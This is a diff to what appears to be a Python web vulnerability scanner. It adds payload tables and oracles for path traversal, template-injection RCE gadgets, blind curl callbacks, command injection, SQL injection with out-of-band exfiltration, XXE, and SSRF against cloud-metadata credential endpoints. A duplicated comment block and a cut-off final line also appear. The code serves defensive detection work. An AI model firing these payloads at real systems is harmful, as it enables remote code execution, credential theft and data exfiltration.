@@ -1004,6 +1004,98 @@ _LFI_PROBES = [
     ("php://filter/convert.base64-encode/resource=index", re.compile(r"[A-Za-z0-9+/]{80,}={0,2}")),
 ]
 
+# ── LFI / path-traversal — maximally comprehensive payload matrices & oracles ──
+# Every oracle below is EVIDENCE-based (a real file signature, a base64-decoded secret, an executed
+# command's output, or a computed value the literal payload never contains) and is confirmed only
+# when NEW vs the base page — a tutorial/CTF page that already shows /etc/passwd must never FP.
+_LFI_PASSWD_RE   = re.compile(r"root:.*?:0:0:.*?:/", re.S)          # /etc/passwd 1st field
+_LFI_WIN_INI_RE  = re.compile(r"\[extensions\]|\[fonts\]|\[mci extensions\]|16-bit app support", re.I)
+_LFI_BOOT_INI_RE = re.compile(r"\[boot loader\]|\[operating systems\]|multi\(0\)disk\(0\)", re.I)
+# /proc/self/environ — CGI/FastCGI env dump (several of these keys together only exist in a real env)
+_LFI_ENVIRON_RE  = re.compile(r"(?:DOCUMENT_ROOT|SCRIPT_FILENAME|GATEWAY_INTERFACE|SERVER_SOFTWARE|"
+                              r"SERVER_SIGNATURE|PATH_INFO|REQUEST_URI|HTTP_HOST)=")
+# /proc/self/cmdline — NUL-separated argv of the web process
+_LFI_CMDLINE_RE  = re.compile(r"(?:/usr/sbin/apache2|/usr/sbin/httpd|php-fpm|master process|nginx|"
+                              r"/usr/bin/python|gunicorn|/usr/local/bin/php)")
+_LFI_EXPECT_RE   = re.compile(r"uid=\d+\([^)]+\)\s*gid=\d+\(")     # expect:// RCE — `id` output
+_LFI_PHP_SRC_RE  = re.compile(r"<\?php|<\?=")                       # php://filter source disclosure
+# Apache/nginx combined-log line — proof a server log file was actually read
+_LFI_ACCESSLOG_RE = re.compile(r'"(?:GET|POST|HEAD|PUT|OPTIONS|DELETE)\s+\S+\s+HTTP/\d(?:\.\d)?"\s+\d{3}')
+
+# Deep sweeps absorb harmlessly at the filesystem root (extra ../ past / are ignored), so a short
+# depth list already covers most nesting; a couple of shallow depths catch normalizers that collapse.
+_LFI_DEPTHS = (8, 6, 4, 2)
+
+# traversal separators. pre_encoded variants MUST be spliced RAW into the query (_raw_query_req),
+# else InsertionPoint.mutate re-encodes the %xx and defeats the url/double-url/overlong evasion.
+#            label            up-token    one-slash  pre_encoded
+_LFI_NIX_SEPS = [
+    ("plain",         "../",        "/",      False),
+    ("nested-bypass", "....//",     "/",      False),   # strips a single ../ filter -> ../
+    ("url",           "..%2f",      "%2f",    True),
+    ("url-dotslash",  "%2e%2e%2f",  "%2f",    True),
+    ("double-url",    "..%252f",    "%252f",  True),     # decoded once by WAF, once by app
+    ("overlong-utf8", "..%c0%af",   "%c0%af", True),     # overlong UTF-8 encoding of '/'
+]
+_LFI_WIN_SEPS = [
+    ("win-backslash", "..\\",       "\\",     False),
+    ("win-url-bslash","..%5c",      "%5c",    True),
+    ("win-fwdslash",  "../",        "/",      False),    # Windows accepts '/' too
+]
+
+# data:// & php://input RCE oracle — a product the literal payload never contains (product computed
+# at import so there is no hand-arithmetic error), and absent from the base page.
+_LFI_RCE_A, _LFI_RCE_B = 7919, 6553
+_LFI_RCE_PROD = str(_LFI_RCE_A * _LFI_RCE_B)
+_LFI_RCE_PHP  = f"<?php echo {_LFI_RCE_A}*{_LFI_RCE_B}; ?>"
+
+# server log files worth reading (disclosure) and then poisoning (RCE via a PHP User-Agent)
+_LFI_LOG_PATHS = (
+    "var/log/apache2/access.log", "var/log/apache2/error.log", "var/log/apache/access.log",
+    "var/log/nginx/access.log", "var/log/nginx/error.log", "var/log/httpd/access_log",
+    "var/log/httpd/error_log", "var/log/httpd/access.log", "proc/self/fd/10", "proc/self/fd/11",
+)
+
+
+def _lfi_b64_find(body: str, needle: "re.Pattern") -> str:
+    """Scan a response for base64 runs, decode each, and return the first decoded text that matches
+    `needle` (e.g. passwd contents or `<?php`). This is the php://filter oracle: the base64 blob is
+    NOT the literal payload and the decoded secret is absent from base -> reflection-proof."""
+    for m in re.finditer(r"[A-Za-z0-9+/]{24,}={0,2}", body or ""):
+        tok = m.group(0)
+        pad = len(tok) % 4
+        if pad:
+            tok = tok + "=" * (4 - pad)
+        try:
+            dec = _b64.b64decode(tok, validate=False).decode("utf-8", "replace")
+        except Exception:
+            continue
+        if needle.search(dec):
+            return dec
+    return ""
+
+
+def _lfi_source_candidates(url: str) -> list:
+    """Likely server-side source files to disclose via php://filter — derived from the URL's own
+    script name plus the usual config/bootstrap suspects. Bounded so the sweep stays cheap."""
+    try:
+        path = _url.urlparse(url).path
+    except Exception:
+        path = url or ""
+    out = []
+    seg = path.rsplit("/", 1)[-1]
+    if seg and "." in seg:
+        out.append(seg)                         # e.g. view.php
+        out.append(seg.rsplit(".", 1)[0])       # e.g. view
+    out += ["index.php", "index", "config.php", "config", "configuration.php", "db.php",
+            "database.php", "settings.php", "wp-config.php", "../config.php", "includes/config.php"]
+    seen, res = set(), []
+    for c in out:
+        if c and c not in seen:
+            seen.add(c)
+            res.append(c)
+    return res[:8]
+
 # SSTI: unique product so a natural "49" on the page can't cause a false positive.
 _SSTI_PROBES = [
     ("${1337*7331}", "freemarker/mako/JSP-EL"),
@@ -1018,6 +1110,93 @@ _SSTI_PROBES = [
     ("{@math key='x'|1337*7331}", "dustjs"),
 ]
 _SSTI_RESULT = "9801547"          # 1337*7331 = 9801547 (must be the TRUE product, else dead check)
+# NOTE: _SSTI_PROBES / _SSTI_RESULT above are the LEGACY fixed-product list, superseded by the
+# multi-engine reflection-proof machinery below (the new _ssti no longer references them). They are
+# retained only so any external import keeps resolving; they can be deleted once nothing else uses them.
+
+# ── SSTI (deep, multi-engine) ────────────────────────────────────────────────
+# Detection oracle: the engine evaluates arithmetic whose PRODUCT the literal payload never contains
+# (reflection cannot produce it), the product is ABSENT from the baseline page, and a 2nd DISTINCT
+# expression (different random factors) reproduces the behaviour. RCE oracle: a command whose OUTPUT
+# cannot arise from reflection — `id` -> uid=NN(...), or `echo $((A+B))` whose SUM the literal (which
+# carries only the addends A and B) can never contain.
+_SSTI_ID_RE = re.compile(r"uid=\d+\([^)]+\)\s*gid=\d+\(")   # output of `id` — reflection-proof
+
+def _ssti_nonce(seed: str) -> tuple:
+    """Two 4-digit factors derived from a unique seed, so each probe's product/sum is unpredictable
+    and collision-resistant against a number that merely happens to be present on the page."""
+    h = int(_hashlib.sha1(seed.encode("utf-8", "ignore")).hexdigest(), 16)
+    return 1000 + (h % 9000), 1000 + ((h >> 28) % 9000)
+
+# Math-evaluation syntaxes, one per engine family. `AAA`/`BBB` are factor sentinels (chosen so they
+# never collide with the template sigils `{{ }} ${ } #{ } %{ } @( ) [[ ]]`). Several engines share a
+# sigil (`${...}` = Freemarker/Mako/JSP-EL/Thymeleaf) — the label is the best-effort family; the
+# oracle (product present AND literal absent AND absent-from-baseline AND cross-verified) is the proof.
+_SSTI_MATH = [
+    ("jinja2/twig/nunjucks/pebble", "{{AAA*BBB}}"),
+    ("jinja2/twig(spaced)",         "{{ AAA * BBB }}"),
+    ("freemarker/mako/jsp-el",      "${AAA*BBB}"),
+    ("smarty/handlebars",           "${{AAA*BBB}}"),
+    ("ruby-erb/jsp-scriptlet",      "<%=AAA*BBB%>"),
+    ("ognl/struts2",                "%{AAA*BBB}"),
+    ("razor",                       "@(AAA*BBB)"),
+    ("thymeleaf-inline",            "[[${AAA*BBB}]]"),
+    ("spel/jsf-el/thymeleaf",       "#{AAA*BBB}"),
+    ("smarty-native",               "{AAA*BBB}"),
+    ("velocity",                    "#set($zqv=AAA*BBB)$zqv"),
+]
+
+# Per-engine RCE gadgets. `CMDCMD` is the command sentinel; CMDs are single-quote-free so they drop
+# cleanly into the double-quoted string positions below. Java engines (Freemarker/Velocity/Thymeleaf)
+# use OUTPUT-CAPTURING gadgets (Execute / Scanner) so the `id` oracle actually sees uid=...; PHP/Python/
+# Ruby gadgets run through a shell so BOTH `id` and `echo $((A+B))` fire.
+_SSTI_RCE = [
+    # Jinja2 (Python) — several sandbox-escape chains so one blocked global still leaves others
+    ("jinja2",   '{{cycler.__init__.__globals__.os.popen("CMDCMD").read()}}'),
+    ("jinja2",   '{{lipsum.__globals__.os.popen("CMDCMD").read()}}'),
+    ("jinja2",   '{{self.__init__.__globals__.__builtins__.__import__("os").popen("CMDCMD").read()}}'),
+    ("jinja2",   '{{request.application.__globals__.__builtins__.__import__("os").popen("CMDCMD").read()}}'),
+    ("jinja2",   '{{config.__class__.__init__.__globals__["os"].popen("CMDCMD").read()}}'),
+    # Twig (PHP)
+    ("twig",     '{{["CMDCMD"]|map("system")|join}}'),
+    ("twig",     '{{["CMDCMD"]|filter("system")}}'),
+    ("twig",     '{{_self.env.registerUndefinedFilterCallback("system")}}{{_self.env.getFilter("CMDCMD")}}'),
+    # Smarty (PHP)
+    ("smarty",   '{system("CMDCMD")}'),
+    ("smarty",   '{php}system("CMDCMD");{/php}'),
+    # Mako (Python)
+    ("mako",     '${__import__("os").popen("CMDCMD").read()}'),
+    # Ruby ERB
+    ("erb",      '<%= IO.popen("CMDCMD").read %>'),
+    ("erb",      '<%= `CMDCMD` %>'),
+    # Freemarker (Java) — Execute returns the command output
+    ("freemarker", '<#assign ex="freemarker.template.utility.Execute"?new()>${ex("CMDCMD")}'),
+    ("freemarker", '${"freemarker.template.utility.Execute"?new()("CMDCMD")}'),
+    # Velocity (Java) — Scanner captures the process stdout (delimiter that won't appear => whole output)
+    ("velocity", ('#set($zx="")#set($zrt=$zx.class.forName("java.lang.Runtime").getMethod('
+                  '"getRuntime").invoke(null))#set($zis=$zrt.exec("CMDCMD").getInputStream())'
+                  '#set($zsc=$zx.class.forName("java.util.Scanner").getConstructor('
+                  '$zx.class.forName("java.io.InputStream")).newInstance($zis))$zsc.useDelimiter("ZQZQ").next()')),
+    # Thymeleaf / SpEL (Java/Spring) — Scanner captures output
+    ("thymeleaf", ('[[${new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec('
+                   '"CMDCMD").getInputStream()).useDelimiter("ZQZQ").next()}]]')),
+    ("spel",      ('#{new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec('
+                   '"CMDCMD").getInputStream()).useDelimiter("ZQZQ").next()}')),
+    # Nunjucks (Node/JS)
+    ("nunjucks", ('{{range.constructor("return global.process.mainModule.require(\'child_process\')'
+                  '.execSync(\'CMDCMD\').toString()")()}}')),
+]
+
+# Blind SSTI (no reflected output) — engine-driven out-of-band HTTP callback via `curl CBURL`.
+_SSTI_OOB = [
+    '{{cycler.__init__.__globals__.os.popen("curl CBURL").read()}}',
+    '{{["curl CBURL"]|map("system")|join}}',
+    '{system("curl CBURL")}',
+    '${__import__("os").popen("curl CBURL").read()}',
+    '<#assign ex="freemarker.template.utility.Execute"?new()>${ex("curl CBURL")}',
+    '<%= IO.popen("curl CBURL").read %>',
+    '#{T(java.lang.Runtime).getRuntime().exec(new String[]{"curl","CBURL"})}',
+]
 
 # server-side CODE injection (language eval sinks) — time-based blind, control(0s) vs slow(9s).
 # Distinct from _cmdi (OS shell metacharacters) and _sqli (DB sleep): these hit a PHP/Ruby/Perl/
@@ -1037,6 +1216,127 @@ _SQL_SLEEP = {
     "slow": ["' AND SLEEP(5)-- -", "'; WAITFOR DELAY '0:0:5'--", "' AND pg_sleep(5)-- -"],
 }
 _CMD_TIME = [";sleep 5", "|sleep 5", "$(sleep 5)", "`sleep 5`", "& ping -n 6 127.0.0.1 &"]
+
+# ── OS command injection (comprehensive) — payload families + reflection-proof oracles ────────
+# `id` execution signature: `uid=NN(name) gid=NN(` is produced ONLY by actually running `id`; the
+# `;id` payload contains no such text, so a match (absent from the base page) proves execution.
+_CMDI_ID_RE = re.compile(r"uid=\d+\([^)]+\)\s*gid=\d+\(")
+# Every separator / wrapper that starts (or command-substitutes) a second command — unix + windows.
+_CMDI_ID_PAYLOADS = (";id", "|id", "||id", "&&id", "`id`", "$(id)", "\nid", "& id")
+
+# Time-based blind pairs: (control≈0s, slow≈5s, label). The control cancels the endpoint's own
+# latency so only the INJECTED sleep remains in the differential; ping -c/-n provides a ~5s delay
+# on hosts that lack /bin/sleep (busybox) or on Windows (ping -n 6 ≈ 5s of inter-echo waits).
+_CMDI_TIME_PAIRS = (
+    (";sleep 0",                  ";sleep 5",                  "unix ; sleep"),
+    ("|sleep 0",                  "|sleep 5",                  "unix | sleep"),
+    ("&&sleep 0",                 "&&sleep 5",                 "unix && sleep"),
+    ("||sleep 0",                 "||sleep 5",                 "unix || sleep"),
+    ("$(sleep 0)",                "$(sleep 5)",                "unix $(sleep)"),
+    ("`sleep 0`",                 "`sleep 5`",                 "unix `sleep`"),
+    ("\nsleep 0",                 "\nsleep 5",                 "unix newline sleep"),
+    (";ping -c 1 127.0.0.1",      ";ping -c 6 127.0.0.1",      "unix ; ping -c"),
+    ("|ping -c 1 127.0.0.1",      "|ping -c 6 127.0.0.1",      "unix | ping -c"),
+    ("& ping -n 1 127.0.0.1 &",   "& ping -n 6 127.0.0.1 &",   "windows & ping -n"),
+    ("| ping -n 1 127.0.0.1",     "| ping -n 6 127.0.0.1",     "windows | ping -n"),
+)
+_CMDI_TIME_THRESH_MS = 4000   # injected sleep is 5s; require ≥4s delta over the control to beat jitter
+
+
+def _cmdi_marker_payloads(pre: str, mid: str, suf: str) -> list:
+    """Build in-band `echo`-marker probes. Returns (suffix, technique, reflection_proof) tuples.
+
+    The *glued* token `pre+mid+suf` is the oracle. For the unix families it can ONLY appear contiguously
+    when a shell actually ran the command: the literal payload always keeps the three tokens separated by
+    `$(echo …)` / a backtick / the `echo ` keyword, so a plain reflection of the payload never yields the
+    contiguous `premidsuf`. Windows cmd.exe has no `$()` substitution, so its `echo <glued>` probe is
+    confirmed by the strip oracle (_cmdi_executed) instead of by construction."""
+    out: list = []
+    # inline command substitution — needs no separator (value lands mid-command, e.g. `ping <value>`)
+    out.append((f"{pre}$(echo {mid}){suf}", "cmdsub $()", True))
+    out.append((f"{pre}`echo {mid}`{suf}", "cmdsub backtick", True))
+    # separator + echo, with a NESTED substitution so the glued marker is reflection-proof on unix
+    for sep, label in ((";", ";"), ("|", "|"), ("||", "||"), ("&&", "&&"), ("&", "&"), ("\n", "newline")):
+        out.append((f"{sep}echo {pre}$(echo {mid}){suf}", f"sep[{label}] echo", True))
+    # windows cmd.exe: no $()/backtick substitution — plain echo, confirmed by the strip oracle
+    for sep, label in (("&", "&"), ("&&", "&&"), ("|", "|"), ("\n", "newline")):
+        out.append((f"{sep}echo {pre}{mid}{suf}", f"win-sep[{label}] echo", False))
+    return out
+
+
+def _cmdi_executed(text: str, forms: list, glued: str) -> bool:
+    """Strip-based execution oracle for the NON-reflection-proof (windows plain-echo) marker probes.
+    Remove every literal/encoded form of what we SENT from the response; if the glued marker still
+    survives, it was emitted by command execution, not echoed back as part of our payload."""
+    if not text or glued not in text:
+        return False
+    hay = text
+    for form in forms:
+        if form:
+            hay = hay.replace(form, "")
+    return glued in hay
+
+
+import random as _random          # distinct markers for the UNION/OOB computed-value oracle
+
+# ── SQLi deep-probe tables (consumed only by ActiveAuditor._sqli) ─────────────
+# ERROR-BASED: bare syntax breakers PLUS DBMS-specific error-extraction payloads. Each forces a NEW
+# DB error (confirmed by _SQL_ERRORS matching the response but NOT the baseline — reflection-proof,
+# the literal payload never contains the error text). The extraction forms (extractvalue / CONVERT /
+# CAST) additionally prove the value is parsed as SQL, not merely echoed.
+_SQL_ERR_PROBES = [
+    ("'",  "single-quote"),
+    ("\"", "double-quote"),
+    ("')", "paren-quote"),
+    ("\\", "backslash"),
+    ("';", "quote-semicolon"),
+    ("' AND extractvalue(1,concat(0x7e,version()))-- -", "mysql-extractvalue"),
+    ("' AND updatexml(1,concat(0x7e,version()),1)-- -",  "mysql-updatexml"),
+    ("' AND 1=CONVERT(int,@@version)-- -",               "mssql-convert"),
+    ("' AND 1=CAST((SELECT version()) AS int)-- -",      "postgres-cast"),
+    ("' AND 1=(SELECT 1 FROM dual WHERE 1=CTXSYS.DRITHSX.SN(1,(SELECT user FROM dual)))-- -", "oracle-dritHSX"),
+]
+
+# TIME-BASED (statistical + proportional re-confirm): {o}=original value, {d}=delay seconds,
+# {r}=random int, {k}=random pipe key. Covers MySQL/MariaDB, PostgreSQL, MSSQL, Oracle across
+# string / numeric / paren / stacked contexts. The d=0 instance of each template is its OWN control
+# (isolates the sleep from query-shape overhead); the engine then re-confirms with a SMALLER delay so
+# the measured delay must SCALE with {d} — fixed network jitter does not scale, so it is rejected.
+_SQL_TIME_TMPL = [
+    ("mysql",    "string",       "{o}' AND SLEEP({d})-- -"),
+    ("mysql",    "numeric",      "{o} AND SLEEP({d})-- -"),
+    ("mysql",    "paren-string", "{o}') AND SLEEP({d})-- -"),
+    ("mysql",    "string-subq",  "{o}' AND (SELECT 1 FROM (SELECT SLEEP({d}))x)-- -"),
+    ("postgres", "string",       "{o}' AND {r}=(SELECT {r} FROM pg_sleep({d}))-- -"),
+    ("postgres", "numeric",      "{o} AND {r}=(SELECT {r} FROM pg_sleep({d}))-- -"),
+    ("postgres", "stacked",      "{o}'; SELECT pg_sleep({d})-- -"),
+    ("mssql",    "string",       "{o}' WAITFOR DELAY '0:0:{d}'-- -"),
+    ("mssql",    "numeric",      "{o} WAITFOR DELAY '0:0:{d}'-- -"),
+    ("mssql",    "stacked",      "{o}'; WAITFOR DELAY '0:0:{d}'-- -"),
+    ("oracle",   "string",       "{o}' AND {r}=DBMS_PIPE.RECEIVE_MESSAGE('{k}',{d})-- -"),
+    ("oracle",   "numeric",      "{o} AND {r}=DBMS_PIPE.RECEIVE_MESSAGE('{k}',{d})-- -"),
+]
+
+# UNION-based contexts (suffixes appended to the original value). `1=2` suppresses the genuine row so
+# only the UNION-injected row is returned. The last form omits AND for apps that already return no row.
+_UNION_CTX = [
+    ("string",       "' AND 1=2 UNION SELECT {cols}-- -"),
+    ("numeric",      " AND 1=2 UNION SELECT {cols}-- -"),
+    ("paren-string", "') AND 1=2 UNION SELECT {cols}-- -"),
+    ("string-bare",  "' UNION SELECT {cols}-- -"),
+]
+_MAX_UNION_COLS = 10
+
+# STACKED-QUERY in-band markers are usually swallowed (the 2nd statement returns nothing), so stacked
+# support is proven via the stacked TIME templates above and the stacked OOB templates below.
+# OOB / DNS exfil: DBMS-specific callbacks to a Collaborator host. {host}=bare host, {cb}=full URL.
+_SQL_OOB_TMPL = [
+    ("mysql-load_file-unc", "{o}' AND LOAD_FILE(CONCAT('\\\\\\\\',(SELECT version()),'.{host}\\\\a'))-- -"),
+    ("mssql-xp_dirtree",    "{o}'; EXEC master..xp_dirtree '\\\\{host}\\a'-- -"),
+    ("oracle-utl_http",     "{o}' AND (SELECT UTL_HTTP.REQUEST('http://{host}/') FROM dual) IS NOT NULL-- -"),
+    ("oracle-utl_inaddr",   "{o}' AND (SELECT UTL_INADDR.GET_HOST_ADDRESS('{host}') FROM dual) IS NOT NULL-- -"),
+    ("postgres-copy",       "{o}'; COPY (SELECT '') TO PROGRAM 'nslookup {host}'-- -"),
+]
 
 _REDIRECT_PARAMS = {"url", "next", "return", "returnurl", "return_url", "redirect", "redirecturl",
                     "redirect_uri", "dest", "destination", "goto", "continue", "returnto", "return_to",
@@ -1102,6 +1402,38 @@ _EVASIONS = (("inline-comment", _sql_comment), ("mixed-case", _mixcase),
 # XXE in-band proof: a local file read via an external entity that surfaces in the response.
 _XXE_FILE_RE = re.compile(r"root:.*?:0:0:|daemon:.*?:/usr/sbin|\[fonts\]|\[extensions\]|"
                           r"for 16-bit app support|\[boot loader\]", re.IGNORECASE)
+# A DECODED php://filter base64 blob that is server-side script source — a COMPUTED value the literal
+# php://filter payload never contains, so matching it is immune to body-reflection false positives.
+_XXE_PHP_SRC_RE = re.compile(r"<\?php|<\?=|\$_(?:GET|POST|REQUEST|SERVER|SESSION|COOKIE|ENV)\b|"
+                             r"require(?:_once)?\s*\(|include(?:_once)?\s*\(|namespace\s+\w|"
+                             r"function\s+\w+\s*\(", re.IGNORECASE)
+# expect:// (or any entity that spawns a shell) → command output. uid=NNN(name) gid=NNN(name) is `id`.
+_XXE_RCE_RE = re.compile(r"uid=\d+\([^)]+\)\s+gid=\d+\([^)]+\)")
+# Long contiguous base64 run — a php://filter exfil blob candidate in a response body.
+_XXE_B64_BLOB_RE = re.compile(r"[A-Za-z0-9+/]{40,}={0,2}")
+
+
+def _xxe_b64_file_hit(resp_text: str, base_text: str, sig_re) -> str:
+    """Scan a response for base64 blobs ABSENT from the base page, decode each, and return the first
+    decoded chunk matching `sig_re` (e.g. PHP source or /etc/passwd). '' on no hit. Reflection-proof:
+    the decoded bytes are a COMPUTED value the literal php://filter payload never carries, so a page
+    that merely echoes the request body can never trip this oracle."""
+    seen = 0
+    for m in _XXE_B64_BLOB_RE.finditer(resp_text or ""):
+        if seen > 80:
+            break
+        seen += 1
+        blob = m.group(0)
+        if blob in (base_text or ""):            # already on the base page → not our exfil
+            continue
+        pad = blob + "=" * (-len(blob) % 4)
+        try:
+            dec = _b64.b64decode(pad, validate=False).decode("utf-8", "replace")
+        except Exception:
+            continue
+        if sig_re.search(dec):
+            return dec[:400]
+    return ""
 # unkeyed request headers a caching layer commonly forwards to the origin but does NOT include in
 # the cache key — reflecting one into a cached response is web cache poisoning.
 _CACHE_HEADERS = ("X-Forwarded-Host", "X-Forwarded-Scheme", "X-Forwarded-Proto", "X-Host",
@@ -1118,6 +1450,342 @@ _NON_ID_NUMERIC = frozenset((
     "quantity", "amount", "price", "version", "v", "ver", "width", "height", "w", "h", "zoom",
     "lat", "lng", "lon", "timestamp", "ts", "time", "step", "index", "idx", "pageno", "pagenum"))
 
+
+# ── SSRF payload corpus & confirmation oracles ───────────────────────────────
+def _ssrf_ip_reps(host: str = "169.254.169.254") -> list[str]:
+    """Alternate textual encodings of an IPv4 literal that all resolve to the same address but defeat
+    naive blocklists matching only the dotted-decimal form. Covers trailing-dot, decimal dword, single
+    hex, dotted-hex, dotted-octal and IPv4-mapped IPv6 (decimal and hex)."""
+    try:
+        octs = [int(x) for x in host.split(".")]
+        assert len(octs) == 4 and all(0 <= o < 256 for o in octs)
+    except Exception:
+        return [host]
+    dword = (octs[0] << 24) | (octs[1] << 16) | (octs[2] << 8) | octs[3]
+    return [
+        host,                                          # dotted-decimal (baseline)
+        host + ".",                                     # trailing dot
+        str(dword),                                     # decimal dword
+        "0x%08X" % dword,                               # single hex
+        ".".join("0x%02X" % o for o in octs),           # dotted hex
+        ".".join("0%o" % o for o in octs),              # dotted octal
+        "[::ffff:%d.%d.%d.%d]" % tuple(octs),           # IPv4-mapped IPv6 (decimal)
+        "[::ffff:%02x%02x:%02x%02x]" % tuple(octs),     # IPv4-mapped IPv6 (hex)
+    ]
+
+
+def _ssrf_strip(body: str, *payloads: str) -> str:
+    """Remove the injected URL (and its common URL-encodings) from a response body, so a signature
+    match is only possible on content genuinely FETCHED by the server, never on a reflection of our
+    own payload. This is the core false-positive guard for every in-band SSRF oracle below."""
+    hay = body or ""
+    for p in payloads:
+        if not p:
+            continue
+        for form in (p, _url.quote(p, safe=""), _url.quote(p), _url.quote_plus(p)):
+            if form:
+                hay = hay.replace(form, "")
+    return hay
+
+
+# Per-provider cloud-metadata signatures. Each matches tokens that ONLY appear in a real metadata
+# response — or the metadata service's own "missing required header" error, which equally proves the
+# server-side fetch reached the link-local endpoint (GCP/Azure reject header-less requests with a
+# distinctive error rather than data).
+_SSRF_META_AWS = re.compile(
+    r"ami-id|instance-id|iam/security-credentials|placement/availability-zone|"
+    r"\"AccessKeyId\"|\"SecretAccessKey\"|\"Token\"\s*:|block-device-mapping|"
+    r"\"accountId\"|\"privateIp\"", re.I)
+_SSRF_META_GCP = re.compile(
+    r"Missing Metadata-Flavor|Metadata-Flavor:?\s*Google|numericProjectId|"
+    r"\"serviceAccounts\"|oslogin|\"default\"\s*:\s*\{\s*\"aliases\"|"
+    r"service-accounts/default/token", re.I)
+_SSRF_META_AZURE = re.compile(
+    r"\"azEnvironment\"|\"vmId\"|\"subscriptionId\"|\"resourceGroupName\"|"
+    r"Required metadata header not specified|\"osProfile\"|\"vmScaleSetName\"", re.I)
+_SSRF_META_ALI = re.compile(
+    r"zone-id|region-id|owner-account-id|ram/security-credentials|dns-conf|instance/instance-type", re.I)
+
+# (provider, path-after-host, signature, host). Hosts that are IPv4 literals get the full encoding
+# matrix from _ssrf_ip_reps(); hostnames (metadata.google.internal) are used verbatim.
+_SSRF_META_TARGETS = [
+    ("AWS",     "/latest/meta-data/",                                           _SSRF_META_AWS,   "169.254.169.254"),
+    ("AWS",     "/latest/meta-data/iam/security-credentials/",                  _SSRF_META_AWS,   "169.254.169.254"),
+    ("AWS",     "/latest/dynamic/instance-identity/document",                   _SSRF_META_AWS,   "169.254.169.254"),
+    ("GCP",     "/computeMetadata/v1/instance/service-accounts/default/token",  _SSRF_META_GCP,   "metadata.google.internal"),
+    ("GCP",     "/computeMetadata/v1/",                                         _SSRF_META_GCP,   "metadata.google.internal"),
+    ("Azure",   "/metadata/instance?api-version=2021-02-01",                    _SSRF_META_AZURE, "169.254.169.254"),
+    ("Alibaba", "/latest/meta-data/",                                           _SSRF_META_ALI,   "100.100.100.200"),
+]
+
+# Internal-service banner signatures — a match ABSENT from the baseline and surviving reflection-strip
+# means the server opened an internal socket and handed us the back-end's response.
+_SSRF_BANNER = re.compile(
+    r"SSH-\d\.\d|220[ -][\w.\-]+ (?:E?SMTP|FTP)|-ERR wrong number of arguments|"
+    r"-NOAUTH Authentication required|-DENIED|\+PONG|redis_version:|"
+    r"It looks like you are trying to access MongoDB over HTTP|mongodb://|"
+    r"\"cluster_name\"\s*:\s*\"|lucene_version|"            # Elasticsearch root JSON
+    r"X-Jenkins:|\"apiVersion\".*kubernetes|docker/|\"ApiVersion\"|"
+    r"HTTP/1\.[01] \d{3} ", re.I | re.M)
+
+# host:port pairs probed over the fetcher — curated, bounded set across IPv4 loopback and IPv6 [::1].
+_SSRF_INTERNAL = [
+    ("127.0.0.1", 6379),    # Redis
+    ("127.0.0.1", 9200),    # Elasticsearch
+    ("127.0.0.1", 27017),   # MongoDB
+    ("127.0.0.1", 8080),    # internal HTTP / app admin
+    ("127.0.0.1", 2375),    # Docker API
+    ("127.0.0.1", 22),      # SSH
+    ("[::1]", 80),          # IPv6 loopback HTTP
+    ("[::1]", 6379),        # IPv6 loopback Redis
+]
+
+# Protocol-smuggling probes: (label, payload, signature). file:// is confirmed by local-file contents
+# (_XXE_FILE_RE, reused — defined above), dict:// & gopher:// by an internal-service banner.
+_SSRF_PROTO = [
+    ("file",   "file:///etc/passwd",                                             _XXE_FILE_RE),
+    ("file",   "file:///c:/windows/win.ini",                                     _XXE_FILE_RE),
+    ("file",   "file:///proc/self/environ",                                      re.compile(r"PATH=|HOME=/|USER=", re.I)),
+    ("dict",   "dict://127.0.0.1:6379/info",                                     _SSRF_BANNER),
+    ("dict",   "dict://127.0.0.1:11211/stats",                                   _SSRF_BANNER),
+    ("gopher", "gopher://127.0.0.1:6379/_%2A1%0d%0a%244%0d%0aINFO%0d%0a",        _SSRF_BANNER),
+]
+
+
+# ── SQLi deep-probe tables (consumed only by ActiveAuditor._sqli) ─────────────
+# ERROR-BASED: bare syntax breakers PLUS DBMS-specific error-extraction payloads. Each forces a NEW
+# DB error (confirmed by _SQL_ERRORS matching the response but NOT the baseline — reflection-proof,
+# the literal payload never contains the error text). The extraction forms (extractvalue / CONVERT /
+# CAST) additionally prove the value is parsed as SQL, not merely echoed.
+
+# TIME-BASED (statistical + proportional re-confirm): {o}=original value, {d}=delay seconds,
+# {r}=random int, {k}=random pipe key. Covers MySQL/MariaDB, PostgreSQL, MSSQL, Oracle across
+# string / numeric / paren / stacked contexts. The d=0 instance of each template is its OWN control
+# (isolates the sleep from query-shape overhead); the engine then re-confirms with a SMALLER delay so
+# the measured delay must SCALE with {d} — fixed network jitter does not scale, so it is rejected.
+
+# UNION-based contexts (suffixes appended to the original value). `1=2` suppresses the genuine row so
+# only the UNION-injected row is returned. The last form omits AND for apps that already return no row.
+
+# STACKED-QUERY in-band markers are usually swallowed (the 2nd statement returns nothing), so stacked
+# support is proven via the stacked TIME templates above and the stacked OOB templates below.
+# OOB / DNS exfil: DBMS-specific callbacks to a Collaborator host. {host}=bare host, {o}=original.
+
+
+# ── XSS: context classification + context-specific breakout vectors ───────────
+# Attributes whose value is a URI — a javascript: scheme here is XSS without any tag breakout.
+_XSS_URI_ATTRS = {"href", "src", "action", "formaction", "xlink:href", "data", "poster",
+                  "background", "cite", "longdesc", "usemap", "profile", "manifest",
+                  "codebase", "srcdoc"}
+# Tag-open / attribute-name / unquoted-value scanners for the classifier.
+_XSS_TAGNAME_RE = re.compile(r"<\s*(/?)\s*([a-zA-Z][\w:-]*)")
+_XSS_ATTRNAME_RE = re.compile(r'([a-zA-Z_:][\w:.-]*)\s*=\s*["\']?[^"\'<>=]*$')
+# DOM sinks whose presence next to a reflected canary inside <script> hints at DOM-based XSS.
+_XSS_DOM_SINK_RE = re.compile(
+    r"document\.write(?:ln)?\s*\(|\.innerHTML\b|\.outerHTML\b|insertAdjacentHTML|"
+    r"\beval\s*\(|\bsetTimeout\s*\(|\bsetInterval\s*\(|\bFunction\s*\(|"
+    r"location\s*=|location\.(?:href|hash|search|assign|replace)|\.src\s*=|"
+    r"document\.cookie|createContextualFragment", re.I)
+# Confirms a javascript: URI reflected raw inside a URI-bearing attribute (scheme not encoded).
+_XSS_JS_URI_RE = re.compile(
+    r'(?i)(?:href|src|xlink:href|action|formaction|data|poster|cite|srcdoc)'
+    r'\s*=\s*["\']?\s*javascript:alert\(1\)')
+# Multi-context polyglot: terminates the common raw-text/RCDATA/attr contexts then opens <svg>.
+_XSS_POLYGLOT = ("'\"></title></textarea></style></script></noscript></template>"
